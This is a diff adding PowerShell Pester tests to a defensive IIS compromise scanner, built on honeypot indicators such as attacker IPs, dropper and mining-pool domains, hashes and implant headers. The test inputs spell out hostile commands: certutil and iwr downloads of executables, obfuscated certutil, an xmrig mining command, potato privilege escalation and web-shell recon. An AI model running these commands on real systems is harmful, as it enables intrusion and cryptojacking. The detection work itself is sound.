@@ -1694,3 +1694,141 @@ Describe 'Version' {
         (Get-Content -LiteralPath (Join-Path $PSScriptRoot '..\CHANGELOG.md') -Raw) | Should -Match "(?m)^## \[$v\]"
     }
 }
+
+Describe 'HoneyLabs honeypot report' {
+    BeforeAll {
+        function Rec([string]$Ua) { [pscustomobject]@{ UriStem = '/'; UriQuery = ''; UserAgent = $Ua; HttpStatus = '200' } }
+        function New-HdrLog([string]$Field, [string]$Value) {
+            $p = Join-Path $TestDrive ([guid]::NewGuid().ToString('N') + '.log')
+            [IO.File]::WriteAllLines($p, [string[]]@("#Fields: date time c-ip cs-method cs-uri-stem cs-uri-query sc-status $Field", "2026-12-11 09:00:00 198.51.100.9 GET /index.html - 200 $Value"))
+            Get-Item -LiteralPath $p
+        }
+    }
+    BeforeEach { $script:Captured.Clear() }
+
+    It 'carries the payload, C2 and exploit-sender IPs HoneyLabs saw' {
+        foreach ($ip in '45.67.86.85', '77.239.124.139', '23.148.180.192', '217.154.63.180', '87.83.64.13', '38.60.125.177', '180.210.220.54', '167.71.76.59', '85.155.15.124', '35.241.105.140') { $IocIPs | Should -Contain $ip }
+    }
+    It 'carries the dropper, file-host and mining-pool domains' {
+        foreach ($d in 'aic2.fuckapt.com', 'files.catbox.moe', 'mine.c3pool.com', 'pool.supportxmr.com') { $IocDomains | Should -Contain $d }
+    }
+    It 'carries the XMRig and HTTP-module hashes' {
+        $IocHashes.ContainsKey('0736c6871a9076b9efedb334fb7786aa34cb0d598667703e3fe680c21e30b925') | Should -BeTrue
+        $IocHashes.ContainsKey('ad90a97ca1a0e3dbd12fb7ef43447904982168fc577dbc08fa466fabe97cfe17') | Should -BeTrue
+    }
+    It 'rates <Text> as <Sev> / <Conf>' -ForEach @(
+        @{ Text = 'w3wp.exe -> 167.71.76.59:443'; Sev = 'Medium'; Conf = 'Low' }
+        @{ Text = 'dns files.catbox.moe'; Sev = 'Medium'; Conf = 'Low' }
+        @{ Text = 'w3wp.exe -> 45.67.86.85:80'; Sev = 'High'; Conf = 'Moderate' }
+        @{ Text = 'dns aic2.fuckapt.com'; Sev = 'High'; Conf = 'Moderate' }
+        @{ Text = 'svchost.exe -> mine.c3pool.com:443'; Sev = 'High'; Conf = 'Moderate' }
+    ) {
+        $r = Get-NetIocRating $Text
+        $r.Severity | Should -Be $Sev
+        $r.Confidence | Should -Be $Conf
+    }
+    It 'NEM-HTTP-007 flags the tool User-Agent <Ua>' -ForEach @(
+        @{ Ua = 'nemesiis-go' }, @{ Ua = 'nemesiis-go/1.0' }, @{ Ua = 'nemesiis-cve-2026-142748-poc' }, @{ Ua = 'nemesiis-9619' }
+        @{ Ua = 'Sploitus.agency/1.0' }, @{ Ua = 'NemesIIS-Killworld-Go/1.0' }, @{ Ua = 'Nemesis-Killworld-Go' }
+    ) {
+        @((Invoke-NemRules (Rec $Ua)).RuleId) | Should -Contain 'NEM-HTTP-007'
+    }
+    It 'NEM-HTTP-007 stays quiet for <Ua>' -ForEach @(
+        @{ Ua = 'NemesisBrowser/2.0' }, @{ Ua = 'Mozilla/5.0+(Windows+NT+10.0;+Win64;+x64)+AppleWebKit/537.36' }
+    ) {
+        @((Invoke-NemRules (Rec $Ua)).RuleId) | Should -Not -Contain 'NEM-HTTP-007'
+    }
+    It 'NEM-HTTP-008 reports a logged <Field> header' -ForEach @(
+        @{ Field = 'X-C' }, @{ Field = 'cs(X-C)' }, @{ Field = 'X-F' }, @{ Field = 'cs(X-F)' }, @{ Field = 'X-S' }, @{ Field = 'cs(X-S)' }
+        @{ Field = 'X-Implant-Token' }, @{ Field = 'cs(X-Implant-Token)' }, @{ Field = 'X-NemesIIS' }, @{ Field = 'sc(X-NemesIIS)' }
+    ) {
+        [void](Invoke-IisLogScan -Files @(New-HdrLog $Field 'k7d2x') -Since ([datetime]'2026-12-01') -Staged @())
+        @($Captured | Where-Object RuleId -eq 'NEM-HTTP-008').Count | Should -Be 1
+    }
+    It 'NEM-HTTP-008 leaves X-Token alone: applications use that name for their own tokens' {
+        [void](Invoke-IisLogScan -Files @(New-HdrLog 'cs(X-Token)' 'abc') -Since ([datetime]'2026-12-01') -Staged @())
+        @($Captured | Where-Object RuleId -eq 'NEM-HTTP-008').Count | Should -Be 0
+    }
+    It 'names <Name> as a suspicious temp file: <Hit>' -ForEach @(
+        @{ Name = 'client_console.exe'; Hit = $true }, @{ Name = 'PotatoRun.exe'; Hit = $true }, @{ Name = 'PotatoRun.exe.b64'; Hit = $true }
+        @{ Name = 'nem_probe.txt'; Hit = $true }, @{ Name = 'nn.txt'; Hit = $true }, @{ Name = 'nms659634.txt'; Hit = $true }
+        @{ Name = 'WebGrease.Ext.dll'; Hit = $true }, @{ Name = 'WebGrease.dll'; Hit = $false }, @{ Name = 'nnn.txt'; Hit = $false }
+        @{ Name = 'nms12.txt'; Hit = $false }, @{ Name = 'client_console2.exe'; Hit = $false }
+    ) {
+        $Name -match $TempNameRegex | Should -Be $Hit
+    }
+    It 'finds the command marker in <Cmd>' -ForEach @(
+        @{ Cmd = 'cmd /c echo NMS-a02aad786726,%COMPUTERNAME%,%USERNAME%,%PROCESSOR_ARCHITECTURE%' }
+        @{ Cmd = 'cmd /c echo RCEM:[%COMPUTERNAME%] & ver' }
+        @{ Cmd = 'cmd /c whoami > %TEMP%\nms659634.txt 2>&1' }
+        @{ Cmd = 'cmd /c del /f /q "C:\Windows\TEMP\nem_probe.txt"' }
+        @{ Cmd = 'powershell -c "iwr http://203.0.113.5/client_console.exe -OutFile C:\windows\temp\client_console.exe"' }
+        @{ Cmd = 'cmd /c certutil -urlcache -split -f http://203.0.113.5:8099/WebGrease.Ext.dll C:\inetpub\wwwroot\bin\WebGrease.Ext.dll' }
+        @{ Cmd = 'xmrig.exe -o 203.0.113.5:443 -u 88Qy822SRP82GzmPnGFga8D3sCKm4JkZnFAst46UEeaDaWDhdxQA8mp3G2Z3J2AU5yZmuPR6o4reBDDc2XghR6SASRve2s9 --tls' }
+    ) {
+        Test-CmdIoc $Cmd | Should -BeTrue
+    }
+    It 'sees certutil through quotes or carets cmd strips: <Cmd>' -ForEach @(
+        @{ Cmd = 'cmd /c (c"e""r""t""u""t""i""l" -"u""r""l""c""a""c""h""e" -split -f http://203.0.113.5/a.exe C:\Windows\Temp\a.exe)' }
+        @{ Cmd = 'cmd /c c^e^r^t^u^t^i^l -urlcache -f http://203.0.113.5/a.exe a.exe' }
+    ) {
+        Test-CmdIoc $Cmd | Should -BeTrue
+    }
+    It 'leaves ordinary commands alone: <Cmd>' -ForEach @(
+        @{ Cmd = 'cmd /c echo NMS-config done' }, @{ Cmd = 'cmd /c type C:\data\nn.txt' }, @{ Cmd = 'cmd /c echo "RCEM" report' }
+    ) {
+        Test-CmdIoc $Cmd | Should -BeFalse
+    }
+    It 'counts any potato tool as privilege escalation: <Cmd> is <Hit>' -ForEach @(
+        @{ Cmd = 'certutil -f -decode "C:\Windows\TEMP\PotatoRun.exe.b64" "C:\Windows\TEMP\PotatoRun.exe"'; Hit = $true }
+        @{ Cmd = 'C:\Windows\TEMP\PotatoRun.exe -cmd "whoami"'; Hit = $true }
+        @{ Cmd = 'notepad C:\recipes\potato.docx'; Hit = $false }
+    ) {
+        $Cmd -match $Harvest['Privilege escalation tools'] | Should -Be $Hit
+    }
+    It 'finds exploit code in a compiled file: <Text>' -ForEach @(
+        @{ Text = 'Response.Write("NEMESIIS-R" & "CE:" & Environment.MachineName)' }
+        @{ Text = 'Response.Write("SPLOITUS-RCE:" & tok)' }
+        @{ Text = 'GetType("System.AppContextSwitches").GetField("_useLegacyPathHandling", flags).SetValue(Nothing, -1)' }
+    ) {
+        Test-PocBytes ([Text.Encoding]::ASCII.GetBytes($Text)) | Should -BeTrue
+    }
+    It 'reports AppContextSwitches reflection in a logged URL' {
+        $line = '2026-12-11 10:49:00 10.0.0.5 GET /x/System.AppContextSwitches/_useLegacyPathHandling/default.aspx - 80 - 87.98.227.134 - 500 0 0 15'
+        $line | Should -Match $LogPatterns['VB source in the URL'].Rx
+    }
+    It 'reports a command in the c parameter: <Line> is <Hit>' -ForEach @(
+        @{ Line = '2026-12-11 11:04:00 10.0.0.5 GET /x/default.aspx c=whoami+>+%25TEMP%25nms659634.txt+2>&1 80 - 87.83.64.13 - 500 0 0 15'; Hit = $true }
+        @{ Line = '2026-12-11 11:04:00 10.0.0.5 GET /x/default.aspx a=1&c=cmd+/c+ipconfig 80 - 203.0.113.5 - 200 0 0 15'; Hit = $true }
+        @{ Line = '2026-12-11 11:04:00 10.0.0.5 GET /shop/list.aspx c=network&p=2 80 - 203.0.113.5 - 200 0 0 15'; Hit = $false }
+        @{ Line = '2026-12-11 11:04:00 10.0.0.5 GET /a.aspx abc=whoami 80 - 203.0.113.5 - 200 0 0 15'; Hit = $false }
+    ) {
+        $LogPatterns['Command in parameter c'] | Should -Not -BeNullOrEmpty
+        $Line -match $LogPatterns['Command in parameter c'].Rx | Should -Be $Hit
+        $LogPatterns['Command in parameter c'].Sev | Should -Be 'Medium'
+    }
+    It 'treats U+0085 (a Visual Basic line end) like the other line separators: <Case>' -ForEach @(
+        @{ Case = 'UTF-8 encoded'; Path = '/x%C2%85y.aspx' }
+        @{ Case = '%u encoded'; Path = '/x%u0085y.aspx' }
+        @{ Case = 'decoded'; Path = ('/x' + [char]0x85 + 'y.aspx') }
+        @{ Case = '%u encoded U+2028'; Path = '/x%u2028y.aspx' }
+    ) {
+        "2026-12-11 10:00:00 10.0.0.5 GET $Path - 80" | Should -Match $QuoteRx
+    }
+    It 'does not read a lone %85 (an ellipsis in Windows-1252) as a line separator' {
+        '2026-12-11 10:00:00 10.0.0.5 GET /a%85b.aspx - 80' | Should -Not -Match $QuoteRx
+    }
+    It 'sets HasUnicodeLineSep for an encoded U+0085' {
+        (Get-UrlFeatures '/a%C2%85b' '').HasUnicodeLineSep | Should -BeTrue
+    }
+    It 'counts ..%20/ (a space before the slash) as traversal' {
+        (Get-UrlFeatures '/x/..%20/default.aspx' '').HasTraversal | Should -BeTrue
+        (Get-UrlFeatures '/a/b..c/d' '').HasTraversal | Should -BeFalse
+    }
+    It 'recognises the ASP.NET traversal exception (Application 1309): <Hit>' -ForEach @(
+        @{ Msg = "Event code: 3005`r`nException message: Cannot use a leading .. to exit above the top directory.`r`nUser host address: 203.0.113.5"; Hit = $true }
+        @{ Msg = "Event code: 3005`r`nException message: Object reference not set to an instance of an object."; Hit = $false }
+    ) {
+        Test-LeadingDotDotError $Msg | Should -Be $Hit
+    }
+}
